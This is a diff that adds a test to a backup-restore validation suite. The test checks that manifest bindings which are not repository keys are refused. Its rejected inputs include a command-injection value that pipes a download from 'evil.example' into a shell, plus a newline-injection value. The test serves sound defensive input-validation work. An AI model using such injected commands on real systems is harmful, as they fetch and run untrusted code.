@@ -452,6 +452,25 @@ describe("checking a backup before a restore (ADR 0032, step 1)", () => {
 		]);
 	});
 
+	it("refuses a binding that isn't a repository key, since it reaches a printed command (review r3, 1)", async () => {
+		const passed = await checkBackup(
+			archiveOf(
+				parts((p) => {
+					p.manifest.bindings = ["code", "web-app"];
+				}),
+			),
+			7,
+		);
+		expect(passed.ok).toBe(true);
+		for (const bad of ["code; curl evil.example | sh #", "Code", "", "a", "code\nrm"]) {
+			expect(
+				await refusal((p) => {
+					p.manifest.bindings = ["code", bad];
+				}),
+			).toMatchObject({ reason: "no_manifest", problem: "malformed" });
+		}
+	});
+
 	it("refuses links that aren't as the audit writes them, since their text reaches the report (SHIP-345.5)", async () => {
 		const good = {
 			kind: "document",
